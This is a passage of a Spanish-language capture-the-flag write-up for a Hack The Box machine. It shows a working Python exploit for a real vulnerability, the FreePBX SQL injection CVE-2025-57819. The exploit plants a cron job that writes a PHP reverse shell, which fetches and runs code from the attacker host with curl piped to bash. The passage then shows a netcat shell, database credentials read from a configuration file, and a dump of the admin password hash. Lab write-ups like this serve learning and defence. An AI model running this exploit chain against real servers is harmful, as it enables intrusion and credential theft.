+</span></span><span class=line><span class=ln>11</span><span class=cl>80/tcp  open  http     Apache httpd 2.4.6 <span class=o>((</span>CentOS<span class=o>)</span> OpenSSL/1.0.2k-fips PHP/7.4.16<span class=o>)</span>
+</span></span><span class=line><span class=ln>12</span><span class=cl><span class=p>|</span>_http-title: Did not follow redirect to http://connected.htb/
+</span></span><span class=line><span class=ln>13</span><span class=cl><span class=p>|</span>_http-server-header: Apache/2.4.6 <span class=o>(</span>CentOS<span class=o>)</span> OpenSSL/1.0.2k-fips PHP/7.4.16
+</span></span><span class=line><span class=ln>14</span><span class=cl>443/tcp open  ssl/http Apache httpd 2.4.6 <span class=o>((</span>CentOS<span class=o>)</span> OpenSSL/1.0.2k-fips PHP/7.4.16<span class=o>)</span>
+</span></span><span class=line><span class=ln>15</span><span class=cl><span class=p>|</span>_ssl-date: TLS randomness does not represent <span class=nb>time</span>
+</span></span><span class=line><span class=ln>16</span><span class=cl><span class=p>|</span> ssl-cert: Subject: <span class=nv>commonName</span><span class=o>=</span>pbxconnect/organizationName<span class=o>=</span>SomeOrganization/stateOrProvinceName<span class=o>=</span>SomeState/countryName<span class=o>=</span>--
+</span></span><span class=line><span class=ln>17</span><span class=cl><span class=p>|</span> Not valid before: 2025-11-30T14:07:27
+</span></span><span class=line><span class=ln>18</span><span class=cl><span class=p>|</span>_Not valid after:  2026-11-30T14:07:27
+</span></span><span class=line><span class=ln>19</span><span class=cl><span class=p>|</span>_http-server-header: Apache/2.4.6 <span class=o>(</span>CentOS<span class=o>)</span> OpenSSL/1.0.2k-fips PHP/7.4.16
+</span></span><span class=line><span class=ln>20</span><span class=cl><span class=p>|</span>_http-title: <span class=m>400</span> Bad Request
+</span></span><span class=line><span class=ln>21</span><span class=cl>
+</span></span><span class=line><span class=ln>22</span><span class=cl>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span class=line><span class=ln>23</span><span class=cl><span class=c1># Nmap done at Sat Jun  6 17:07:09 2026 -- 1 IP address (1 host up) scanned in 35.25 seconds</span></span></span></code></pre></div></div></div><h3 id=web-site---puerto-80>Web Site - Puerto 80</h3><p>El sitio web nos redirige al dominio <code>connected.htb</code> el cual agregamos al archivo <code class=inline-code-path>/etc/hosts</code>.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl>❯ curl -sI 10.129.64.248
+</span></span><span class=line><span class=ln>2</span><span class=cl>HTTP/1.1 <span class=m>301</span> Moved Permanently
+</span></span><span class=line><span class=ln>3</span><span class=cl>Date: Sat, <span class=m>06</span> Jun <span class=m>2026</span> 21:06:47 GMT
+</span></span><span class=line><span class=ln>4</span><span class=cl>Server: Apache/2.4.6 <span class=o>(</span>CentOS<span class=o>)</span> OpenSSL/1.0.2k-fips PHP/7.4.16
+</span></span><span class=line><span class=ln>5</span><span class=cl>Location: http://connected.htb/
+</span></span><span class=line><span class=ln>6</span><span class=cl>Content-Type: text/html<span class=p>;</span> <span class=nv>charset</span><span class=o>=</span>iso-8859-1
+</span></span><span class=line><span class=ln>7</span><span class=cl>
+</span></span><span class=line><span class=ln>8</span><span class=cl>❯</span></span></code></pre></div></div></div><p>Los headers muestran un servidor <code>Apache 2.4.6</code> y <code>PHP 7.4.16</code>. Ademas de una redireccion a <code class=inline-code-path>/admin</code>.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl>❯ curl -sI connected.htb
+</span></span><span class=line><span class=ln>2</span><span class=cl>HTTP/1.1 <span class=m>302</span> Found
+</span></span><span class=line><span class=ln>3</span><span class=cl>Date: Sat, <span class=m>06</span> Jun <span class=m>2026</span> 21:07:05 GMT
+</span></span><span class=line><span class=ln>4</span><span class=cl>Server: Apache/2.4.6 <span class=o>(</span>CentOS<span class=o>)</span> OpenSSL/1.0.2k-fips PHP/7.4.16
+</span></span><span class=line><span class=ln>5</span><span class=cl>X-Powered-By: PHP/7.4.16
+</span></span><span class=line><span class=ln>6</span><span class=cl>Location: /admin
+</span></span><span class=line><span class=ln>7</span><span class=cl>Content-Type: text/html<span class=p>;</span> <span class=nv>charset</span><span class=o>=</span>UTF-8
+</span></span><span class=line><span class=ln>8</span><span class=cl>
+</span></span><span class=line><span class=ln>9</span><span class=cl>❯</span></span></code></pre></div></div></div><p>Se describe al sitio como <strong>FreePBX</strong> en su version <code>16.0.40.7</code>.
+<img src=https://sckull.github.io/posts/connected/2026_1508576060357.png alt width=971 height=806 class=content-img loading=lazy decoding=async></p><h3 id=web-site---puerto-443>Web Site - Puerto 443</h3><p>Para el puerto 443 se muestra la misma plataforma.
+<img src=https://sckull.github.io/posts/connected/2026_1510556060355.png alt width=968 height=351 class=content-img loading=lazy decoding=async></p><h2 id=user---asterisk>User - Asterisk</h2><h3 id=freepbx---cve-2025-57819>FreePBX - CVE-2025-57819</h3><p>FreePBX tiene la vulnerabilidad Authentication Bypass que puede encadenarse con una vulnerabilidad SQL Injection y manipular la base de datos para lograr un RCE (<a href=https://github.com/FreePBX/security-reporting/security/advisories/GHSA-m42g-xg4c-5f3h>CVE-2025-57819</a>). A traves del SQL Injection es posible la creacion de <a href=https://isc.sans.edu/diary/32350>cronjobs</a> y creacion de <a href=https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819/blob/main/watchTowr-vs-FreePBX-CVE-2025-57819.py#L66>usuarios privilegiados</a>.</p><p>Basados en un exploit de esta vulnerabilidad (<a href=https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819/tree/main>CVE-2025-57819 FreePBX Pre-Auth RCE</a>) creamos un cronjob que ejecuta una shell inversa utilizando <a href=https://github.com/sckull/shells>shells</a>.</p><div class=codeblock data-language=python data-title data-symbol><div class=codeblock__header><span class=codeblock__title>python</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-python data-lang=python><span class=line><span class=ln> 1</span><span class=cl><span class=kn>import</span> <span class=nn>requests</span><span class=o>,</span> <span class=nn>random</span><span class=o>,</span> <span class=nn>string</span><span class=o>,</span> <span class=nn>time</span>
+</span></span><span class=line><span class=ln> 2</span><span class=cl>
+</span></span><span class=line><span class=ln> 3</span><span class=cl><span class=c1># Base64 revshell:</span>
+</span></span><span class=line><span class=ln> 4</span><span class=cl><span class=c1># PD9waHAgc3lzdGVtKCdjdXJsIDEwLjEwLjE0LjQ5OjgwMDAvMTAuMTAuMTQuNDk6MTMzNXwgYmFzaCAnKTsgPz4=</span>
+</span></span><span class=line><span class=ln> 5</span><span class=cl><span class=c1># &lt;?php system(&#39;curl 10.10.14.49:8000/10.10.14.49:1335| bash &#39;); ?&gt;</span>
+</span></span><span class=line><span class=ln> 6</span><span class=cl>
+</span></span><span class=line><span class=ln> 7</span><span class=cl><span class=n>host</span> <span class=o>=</span> <span class=s1>&#39;http://connected.htb&#39;</span>
+</span></span><span class=line><span class=ln> 8</span><span class=cl><span class=n>target</span> <span class=o>=</span> <span class=sa>f</span><span class=s1>&#39;</span><span class=si>{</span><span class=n>host</span><span class=si>}</span><span class=s1>/admin/ajax.php&#39;</span>
+</span></span><span class=line><span class=ln> 9</span><span class=cl><span class=c1># proxies = {&#39;http&#39;:&#39;http://localhost:8080&#39;}</span>
+</span></span><span class=line><span class=ln>10</span><span class=cl><span class=n>random_value</span> <span class=o>=</span> <span class=s1>&#39;&#39;</span><span class=o>.</span><span class=n>join</span><span class=p>(</span><span class=n>random</span><span class=o>.</span><span class=n>choice</span><span class=p>(</span><span class=n>string</span><span class=o>.</span><span class=n>ascii_lowercase</span> <span class=o>+</span> <span class=n>string</span><span class=o>.</span><span class=n>digits</span><span class=p>)</span> <span class=k>for</span> <span class=n>_</span> <span class=ow>in</span> <span class=nb>range</span><span class=p>(</span><span class=mi>10</span><span class=p>))</span>
+</span></span><span class=line><span class=ln>11</span><span class=cl>
+</span></span><span class=line><span class=ln>12</span><span class=cl><span class=n>payload</span> <span class=o>=</span> <span class=sa>f</span><span class=s1>&#39;?module=FreePBX</span><span class=se>\\</span><span class=s1>modules</span><span class=se>\\</span><span class=s1>endpoint</span><span class=se>\\</span><span class=s1>ajax&amp;command=model&amp;template=x&amp;model=model&amp;brand=x</span><span class=se>\&#39;</span><span class=s1> ;INSERT INTO cron_jobs (modulename,jobname,command,class,schedule,max_runtime,enabled,execution_order) VALUES (</span><span class=se>\&#39;</span><span class=s1>sysadmin</span><span class=se>\&#39;</span><span class=s1>,</span><span class=se>\&#39;</span><span class=s1>job-</span><span class=si>{</span><span class=n>random_value</span><span class=si>}</span><span class=se>\&#39;</span><span class=s1>,</span><span class=se>\&#39;</span><span class=s1>echo &#34;PD9waHAgc3lzdGVtKCdjdXJsIDEwLjEwLjE0LjQ5OjgwMDAvMTAuMTAuMTQuNDk6MTMzNXwgYmFzaCAnKTsgPz4=&#34;|base64 -d &gt;/var/www/html/reverse-shell-</span><span class=si>{</span><span class=n>random_value</span><span class=si>}</span><span class=s1>.php</span><span class=se>\&#39;</span><span class=s1>,NULL,</span><span class=se>\&#39;</span><span class=s1>* * * * *</span><span class=se>\&#39;</span><span class=s1>,30,1,1) -- &#39;</span>
+</span></span><span class=line><span class=ln>13</span><span class=cl>
+</span></span><span class=line><span class=ln>14</span><span class=cl><span class=nb>print</span><span class=p>(</span><span class=s2>&#34;[+] Creating cronjob with Reverse Shell&#34;</span><span class=p>)</span>
+</span></span><span class=line><span class=ln>15</span><span class=cl>
+</span></span><span class=line><span class=ln>16</span><span class=cl><span class=n>requests</span><span class=o>.</span><span class=n>get</span><span class=p>(</span><span class=n>target</span> <span class=o>+</span> <span class=n>payload</span><span class=p>,</span> <span class=n>verify</span> <span class=o>=</span> <span class=kc>False</span><span class=p>)</span>
+</span></span><span class=line><span class=ln>17</span><span class=cl><span class=n>time</span><span class=o>.</span><span class=n>sleep</span><span class=p>(</span><span class=mi>120</span><span class=p>)</span>
+</span></span><span class=line><span class=ln>18</span><span class=cl><span class=n>rev</span> <span class=o>=</span> <span class=sa>f</span><span class=s1>&#39;</span><span class=si>{</span><span class=n>host</span><span class=si>}</span><span class=s1>/reverse-shell-</span><span class=si>{</span><span class=n>random_value</span><span class=si>}</span><span class=s1>.php&#39;</span>
+</span></span><span class=line><span class=ln>19</span><span class=cl><span class=n>requests</span><span class=o>.</span><span class=n>get</span><span class=p>(</span><span class=n>rev</span><span class=p>)</span>
+</span></span><span class=line><span class=ln>20</span><span class=cl>
+</span></span><span class=line><span class=ln>21</span><span class=cl><span class=nb>print</span><span class=p>(</span><span class=sa>f</span><span class=s2>&#34;[+] Reverse shell: </span><span class=si>{</span><span class=n>rev</span><span class=si>}</span><span class=s2>&#34;</span><span class=p>)</span>
+</span></span><span class=line><span class=ln>22</span><span class=cl><span class=nb>print</span><span class=p>(</span><span class=s2>&#34;[+] Check netcat listener&#34;</span><span class=p>)</span></span></span></code></pre></div></div></div><h3 id=shell>Shell</h3><p>Realizamos la ejecucion del exploit.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl>❯ python ex.py
+</span></span><span class=line><span class=ln>2</span><span class=cl><span class=o>[</span>+<span class=o>]</span> Creating cronjob with Reverse Shell
+</span></span><span class=line><span class=ln>3</span><span class=cl><span class=o>[</span>+<span class=o>]</span> Reverse shell: http://connected.htb/reverse-shell-lclew4bfz5.php
+</span></span><span class=line><span class=ln>4</span><span class=cl><span class=o>[</span>+<span class=o>]</span> Check netcat listener
+</span></span><span class=line><span class=ln>5</span><span class=cl>❯</span></span></code></pre></div></div></div><p>Logrando el acceso como asterisk.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl>❯ rlwrap nc -lvp <span class=m>1335</span>
+</span></span><span class=line><span class=ln> 2</span><span class=cl>listening on <span class=o>[</span>any<span class=o>]</span> <span class=m>1335</span> ...
+</span></span><span class=line><span class=ln> 3</span><span class=cl>connect to <span class=o>[</span>10.10.14.49<span class=o>]</span> from connected.htb <span class=o>[</span>10.129.64.248<span class=o>]</span> <span class=m>36970</span>
+</span></span><span class=line><span class=ln> 4</span><span class=cl>sh: no job control in this shell
+</span></span><span class=line><span class=ln> 5</span><span class=cl>sh-4.2$ whoami<span class=p>;</span>id<span class=p>;</span><span class=nb>pwd</span>
+</span></span><span class=line><span class=ln> 6</span><span class=cl>asterisk
+</span></span><span class=line><span class=ln> 7</span><span class=cl><span class=nv>uid</span><span class=o>=</span>999<span class=o>(</span>asterisk<span class=o>)</span> <span class=nv>gid</span><span class=o>=</span>1000<span class=o>(</span>asterisk<span class=o>)</span> <span class=nv>groups</span><span class=o>=</span>1000<span class=o>(</span>asterisk<span class=o>)</span>
+</span></span><span class=line><span class=ln> 8</span><span class=cl>/var/www/html
+</span></span><span class=line><span class=ln> 9</span><span class=cl>sh-4.2$ <span class=nb>cd</span> /home/asterisk
+</span></span><span class=line><span class=ln>10</span><span class=cl>sh-4.2$ ls
+</span></span><span class=line><span class=ln>11</span><span class=cl>user.txt
+</span></span><span class=line><span class=ln>12</span><span class=cl>sh-4.2$ cat user.txt
+</span></span><span class=line><span class=ln>13</span><span class=cl>75fa14485f23664bc8f5a15dd2f30742
+</span></span><span class=line><span class=ln>14</span><span class=cl>sh-4.2$</span></span></code></pre></div></div></div><h3 id=database>DataBase</h3><p>En el archivo de configuracion <code>freepbx.conf</code> encontramos las credenciales de base de datos.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl>sh-4.2$ cat /etc/freepbx.conf
+</span></span><span class=line><span class=ln> 2</span><span class=cl>&lt;?php
+</span></span><span class=line><span class=ln> 3</span><span class=cl>// This file was generated at 2025-11-30T14:08:27+00:00
+</span></span><span class=line><span class=ln> 4</span><span class=cl>	
+</span></span><span class=line><span class=ln> 5</span><span class=cl><span class=nv>$amp_conf</span><span class=o>[</span><span class=s2>&#34;AMPDBUSER&#34;</span><span class=o>]</span> <span class=o>=</span> <span class=s2>&#34;freepbxuser&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln> 6</span><span class=cl><span class=nv>$amp_conf</span><span class=o>[</span><span class=s2>&#34;AMPDBPASS&#34;</span><span class=o>]</span> <span class=o>=</span> <span class=s2>&#34;mZzDpAGKTmPJ&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln> 7</span><span class=cl><span class=nv>$amp_conf</span><span class=o>[</span><span class=s2>&#34;AMPDBHOST&#34;</span><span class=o>]</span> <span class=o>=</span> <span class=s2>&#34;localhost&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln> 8</span><span class=cl><span class=nv>$amp_conf</span><span class=o>[</span><span class=s2>&#34;AMPDBNAME&#34;</span><span class=o>]</span> <span class=o>=</span> <span class=s2>&#34;asterisk&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln> 9</span><span class=cl><span class=nv>$amp_conf</span><span class=o>[</span><span class=s2>&#34;AMPDBENGINE&#34;</span><span class=o>]</span> <span class=o>=</span> <span class=s2>&#34;mysql&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>10</span><span class=cl><span class=nv>$amp_conf</span><span class=o>[</span><span class=s2>&#34;datasource&#34;</span><span class=o>]</span> <span class=o>=</span> <span class=s2>&#34;&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>11</span><span class=cl>
+</span></span><span class=line><span class=ln>12</span><span class=cl>require_once <span class=s2>&#34;/var/www/html/admin/bootstrap.php&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>13</span><span class=cl>sh-4.2$</span></span></code></pre></div></div></div><p>Encontramos en la base de datos asterisk el hash de la contrasena del usuario admin, sin embargo este hash no fue encontrado en ningun wordlist.<div class="codeblock code-output" data-language=bash data-lines=81><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class="codeblock__body code-output__lines"><div class=code-output__visible><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl><span class=o>[</span>asterisk@connected asterisk<span class=o>]</span>$ mysql -u freepbxuser -pmZzDpAGKTmPJ -D asterisk
+</span></span><span class=line><span class=ln> 2</span><span class=cl>Reading table information <span class=k>for</span> completion of table and column names
+</span></span><span class=line><span class=ln> 3</span><span class=cl>You can turn off this feature to get a quicker startup with -A
+</span></span><span class=line><span class=ln> 4</span><span class=cl>
+</span></span><span class=line><span class=ln> 5</span><span class=cl>Welcome to the MariaDB monitor.  Commands end with <span class=p>;</span> or <span class=se>\g</span>.
+</span></span><span class=line><span class=ln> 6</span><span class=cl>Your MariaDB connection id is <span class=m>364</span>
+</span></span><span class=line><span class=ln> 7</span><span class=cl>Server version: 5.5.65-MariaDB MariaDB Server
+</span></span><span class=line><span class=ln> 8</span><span class=cl>
+</span></span><span class=line><span class=ln> 9</span><span class=cl>Copyright <span class=o>(</span>c<span class=o>)</span> 2000, 2018, Oracle, MariaDB Corporation Ab and others.
+</span></span><span class=line><span class=ln>10</span><span class=cl>
+</span></span><span class=line><span class=ln>11</span><span class=cl>Type <span class=s1>&#39;help;&#39;</span> or <span class=s1>&#39;\h&#39;</span> <span class=k>for</span> help. Type <span class=s1>&#39;\c&#39;</span> to clear the current input statement.
+</span></span><span class=line><span class=ln>12</span><span class=cl>
+</span></span><span class=line><span class=ln>13</span><span class=cl>MariaDB <span class=o>[</span>asterisk<span class=o>]</span>&gt; show databases<span class=p>;</span>
+</span></span><span class=line><span class=ln>14</span><span class=cl>show databases<span class=p>;</span>
+</span></span><span class=line><span class=ln>15</span><span class=cl>+--------------------+
+</span></span><span class=line><span class=ln>16</span><span class=cl><span class=p>|</span> Database           <span class=p>|</span>
+</span></span><span class=line><span class=ln>17</span><span class=cl>+--------------------+
+</span></span><span class=line><span class=ln>18</span><span class=cl><span class=p>|</span> information_schema <span class=p>|</span>
+</span></span><span class=line><span class=ln>19</span><span class=cl><span class=p>|</span> asterisk           <span class=p>|</span>
+</span></span><span class=line><span class=ln>20</span><span class=cl><span class=p>|</span> asteriskcdrdb      <span class=p>|</span>
+</span></span><span class=line><span class=ln>21</span><span class=cl>+--------------------+
+</span></span><span class=line><span class=ln>22</span><span class=cl><span class=m>3</span> rows in <span class=nb>set</span> <span class=o>(</span>0.00 sec<span class=o>)</span>
+</span></span><span class=line><span class=ln>23</span><span class=cl>
+</span></span></code></pre></div></div><details class=code-output__fold data-start=24 data-end=71><summary class=code-output__toggle><span class=code-output__collapsed-label>48 collapsed lines</span><span class=code-output__expanded-label>Collapse 48 lines</span></summary><div class=code-output__context><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>24</span><span class=cl>MariaDB <span class=o>[</span>asterisk<span class=o>]</span>&gt; show tables<span class=p>;</span>
+</span></span><span class=line><span class=ln>25</span><span class=cl>show tables<span class=p>;</span>
+</span></span><span class=line><span class=ln>26</span><span class=cl>+--------------------------------------------+
+</span></span><span class=line><span class=ln>27</span><span class=cl><span class=p>|</span> Tables_in_asterisk                         <span class=p>|</span>
+</span></span><span class=line><span class=ln>28</span><span class=cl>+--------------------------------------------+
+</span></span><span class=line><span class=ln>29</span><span class=cl><span class=p>|</span> admin                                      <span class=p>|</span>
+</span></span><span class=line><span class=ln>30</span><span class=cl><span class=p>|</span> adv_recovery_backuprestore_log             <span class=p>|</span>
+</span></span><span class=line><span class=ln>31</span><span class=cl><span class=p>|</span> adv_recovery_heartbeat_log                 <span class=p>|</span>
+</span></span><span class=line><span class=ln>32</span><span class=cl><span class=p>|</span> adv_recovery_notifications_log             <span class=p>|</span>
+</span></span><span class=line><span class=ln>33</span><span class=cl><span class=p>|</span> adv_recovery_primary_server_settings       <span class=p>|</span>
+</span></span><span class=line><span class=ln>34</span><span class=cl><span class=p>|</span> adv_recovery_serviceswitch_log             <span class=p>|</span>
+</span></span><span class=line><span class=ln>35</span><span class=cl><span class=p>|</span> ampusers                                   <span class=p>|</span>
+</span></span><span class=line><span class=ln>36</span><span class=cl><span class=p>|</span> announcement                               <span class=p>|</span>
+</span></span><span class=line><span class=ln>37</span><span class=cl><span class=c1># [... cut ...]</span>
+</span></span><span class=line><span class=ln>38</span><span class=cl><span class=p>|</span> userman_groups_settings                    <span class=p>|</span>
+</span></span><span class=line><span class=ln>39</span><span class=cl><span class=p>|</span> userman_password_reminder                  <span class=p>|</span>
+</span></span><span class=line><span class=ln>40</span><span class=cl><span class=p>|</span> userman_template_settings                  <span class=p>|</span>
+</span></span><span class=line><span class=ln>41</span><span class=cl><span class=p>|</span> userman_ucp_templates                      <span class=p>|</span>
+</span></span><span class=line><span class=ln>42</span><span class=cl><span class=p>|</span> userman_users                              <span class=p>|</span>
+</span></span><span class=line><span class=ln>43</span><span class=cl><span class=p>|</span> userman_users_settings                     <span class=p>|</span>
+</span></span><span class=line><span class=ln>44</span><span class=cl><span class=p>|</span> users                                      <span class=p>|</span>
+</span></span><span class=line><span class=ln>45</span><span class=cl><span class=p>|</span> vega_gateways                              <span class=p>|</span>
+</span></span><span class=line><span class=ln>46</span><span class=cl><span class=p>|</span> vega_gateways_config                       <span class=p>|</span>
+</span></span><span class=line><span class=ln>47</span><span class=cl><span class=p>|</span> virtual_queue_config                       <span class=p>|</span>
+</span></span><span class=line><span class=ln>48</span><span class=cl><span class=c1># [... cut ...]</span>
+</span></span><span class=line><span class=ln>49</span><span class=cl><span class=p>|</span> zulu_login_tokens                          <span class=p>|</span>
+</span></span><span class=line><span class=ln>50</span><span class=cl><span class=p>|</span> zulu_mobile_tokens                         <span class=p>|</span>
+</span></span><span class=line><span class=ln>51</span><span class=cl><span class=p>|</span> zulu_softphones                            <span class=p>|</span>
+</span></span><span class=line><span class=ln>52</span><span class=cl><span class=p>|</span> zulu_tokens                                <span class=p>|</span>
+</span></span><span class=line><span class=ln>53</span><span class=cl>+--------------------------------------------+
+</span></span><span class=line><span class=ln>54</span><span class=cl><span class=m>361</span> rows in <span class=nb>set</span> <span class=o>(</span>0.00 sec<span class=o>)</span>
+</span></span><span class=line><span class=ln>55</span><span class=cl>
+</span></span><span class=line><span class=ln>56</span><span class=cl>MariaDB <span class=o>[</span>asterisk<span class=o>]</span>&gt; describe ampusers<span class=p>;</span>
+</span></span><span class=line><span class=ln>57</span><span class=cl>describe ampusers<span class=p>;</span>
+</span></span><span class=line><span class=ln>58</span><span class=cl>+----------------+--------------+------+-----+---------+-------+
+</span></span><span class=line><span class=ln>59</span><span class=cl><span class=p>|</span> Field          <span class=p>|</span> Type         <span class=p>|</span> Null <span class=p>|</span> Key <span class=p>|</span> Default <span class=p>|</span> Extra <span class=p>|</span>
+</span></span><span class=line><span class=ln>60</span><span class=cl>+----------------+--------------+------+-----+---------+-------+
+</span></span><span class=line><span class=ln>61</span><span class=cl><span class=p>|</span> username       <span class=p>|</span> varchar<span class=o>(</span>190<span class=o>)</span> <span class=p>|</span> NO   <span class=p>|</span> PRI <span class=p>|</span> NULL    <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>62</span><span class=cl><span class=p>|</span> email          <span class=p>|</span> varchar<span class=o>(</span>40<span class=o>)</span>  <span class=p>|</span> YES  <span class=p>|</span>     <span class=p>|</span>         <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>63</span><span class=cl><span class=p>|</span> extension      <span class=p>|</span> varchar<span class=o>(</span>40<span class=o>)</span>  <span class=p>|</span> YES  <span class=p>|</span>     <span class=p>|</span>         <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>64</span><span class=cl><span class=p>|</span> password_sha1  <span class=p>|</span> varchar<span class=o>(</span>40<span class=o>)</span>  <span class=p>|</span> NO   <span class=p>|</span>     <span class=p>|</span> NULL    <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>65</span><span class=cl><span class=p>|</span> extension_low  <span class=p>|</span> varchar<span class=o>(</span>20<span class=o>)</span>  <span class=p>|</span> NO   <span class=p>|</span>     <span class=p>|</span>         <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>66</span><span class=cl><span class=p>|</span> extension_high <span class=p>|</span> varchar<span class=o>(</span>20<span class=o>)</span>  <span class=p>|</span> NO   <span class=p>|</span>     <span class=p>|</span>         <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>67</span><span class=cl><span class=p>|</span> deptname       <span class=p>|</span> varchar<span class=o>(</span>20<span class=o>)</span>  <span class=p>|</span> NO   <span class=p>|</span>     <span class=p>|</span>         <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>68</span><span class=cl><span class=p>|</span> sections       <span class=p>|</span> longblob     <span class=p>|</span> NO   <span class=p>|</span>     <span class=p>|</span> NULL    <span class=p>|</span>       <span class=p>|</span>
+</span></span><span class=line><span class=ln>69</span><span class=cl>+----------------+--------------+------+-----+---------+-------+
+</span></span><span class=line><span class=ln>70</span><span class=cl><span class=m>8</span> rows in <span class=nb>set</span> <span class=o>(</span>0.00 sec<span class=o>)</span>
+</span></span><span class=line><span class=ln>71</span><span class=cl>
+</span></span></code></pre></div></div></details><div class=code-output__visible><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>72</span><span class=cl>MariaDB <span class=o>[</span>asterisk<span class=o>]</span>&gt; <span class=k>select</span> * from ampusers<span class=p>;</span>
+</span></span><span class=line><span class=ln>73</span><span class=cl><span class=k>select</span> * from ampusers<span class=p>;</span>
+</span></span><span class=line><span class=ln>74</span><span class=cl>+----------+-------+-----------+------------------------------------------+---------------+----------------+----------+----------+
+</span></span><span class=line><span class=ln>75</span><span class=cl><span class=p>|</span> username <span class=p>|</span> email <span class=p>|</span> extension <span class=p>|</span> password_sha1                            <span class=p>|</span> extension_low <span class=p>|</span> extension_high <span class=p>|</span> deptname <span class=p>|</span> sections <span class=p>|</span>
+</span></span><span class=line><span class=ln>76</span><span class=cl>+----------+-------+-----------+------------------------------------------+---------------+----------------+----------+----------+
+</span></span><span class="line hl"><span class=ln>77</span><span class=cl><span class=p>|</span> admin    <span class=p>|</span>       <span class=p>|</span>           <span class=p>|</span> 05c689686a4fad5ce3ec76e7ae5708b1fe2da43a <span class=p>|</span>               <span class=p>|</span>                <span class=p>|</span>          <span class=p>|</span> *        <span class=p>|</span>
+</span></span><span class=line><span class=ln>78</span><span class=cl>+----------+-------+-----------+------------------------------------------+---------------+----------------+----------+----------+
+</span></span><span class=line><span class=ln>79</span><span class=cl><span class=m>1</span> row in <span class=nb>set</span> <span class=o>(</span>0.00 sec<span class=o>)</span>
+</span></span></code></pre></div></div><details class=code-output__fold data-start=80 data-end=81><summary class=code-output__toggle><span class=code-output__collapsed-label>2 collapsed lines</span><span class=code-output__expanded-label>Collapse 2 lines</span></summary><div class=code-output__context><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>80</span><span class=cl>
+</span></span><span class=line><span class=ln>81</span><span class=cl>MariaDB <span class=o>[</span>asterisk<span class=o>]</span>&gt;
+</span></span></code></pre></div></div></details></div><div class="codeblock__body code-output__full" hidden><pre><code>[asterisk@connected asterisk]$ mysql -u freepbxuser -pmZzDpAGKTmPJ -D asterisk
+Reading table information for completion of table and column names
+You can turn off this feature to get a quicker startup with -A
+
+Welcome to the MariaDB monitor.  Commands end with ; or \g.
+Your MariaDB connection id is 364
+Server version: 5.5.65-MariaDB MariaDB Server
+
+Copyright (c) 2000, 2018, Oracle, MariaDB Corporation Ab and others.
+
+Type &#39;help;&#39; or &#39;\h&#39; for help. Type &#39;\c&#39; to clear the current input statement.
+
+MariaDB [asterisk]&gt; show databases;
+show databases;
+&#43;--------------------&#43;
+| Database           |
+&#43;--------------------&#43;
+| information_schema |
+| asterisk           |
+| asteriskcdrdb      |
+&#43;--------------------&#43;
+3 rows in set (0.00 sec)
+
+MariaDB [asterisk]&gt; show tables;
+show tables;
+&#43;--------------------------------------------&#43;
+| Tables_in_asterisk                         |
+&#43;--------------------------------------------&#43;
+| admin                                      |
+| adv_recovery_backuprestore_log             |
+| adv_recovery_heartbeat_log                 |
+| adv_recovery_notifications_log             |
+| adv_recovery_primary_server_settings       |
+| adv_recovery_serviceswitch_log             |
+| ampusers                                   |
+| announcement                               |
+# [... cut ...]
+| userman_groups_settings                    |
+| userman_password_reminder                  |
+| userman_template_settings                  |
+| userman_ucp_templates                      |
+| userman_users                              |
+| userman_users_settings                     |
+| users                                      |
+| vega_gateways                              |
+| vega_gateways_config                       |
+| virtual_queue_config                       |
+# [... cut ...]
+| zulu_login_tokens                          |
+| zulu_mobile_tokens                         |
+| zulu_softphones                            |
+| zulu_tokens                                |
+&#43;--------------------------------------------&#43;
+361 rows in set (0.00 sec)
+
+MariaDB [asterisk]&gt; describe ampusers;
+describe ampusers;
+&#43;----------------&#43;--------------&#43;------&#43;-----&#43;---------&#43;-------&#43;
+| Field          | Type         | Null | Key | Default | Extra |
+&#43;----------------&#43;--------------&#43;------&#43;-----&#43;---------&#43;-------&#43;
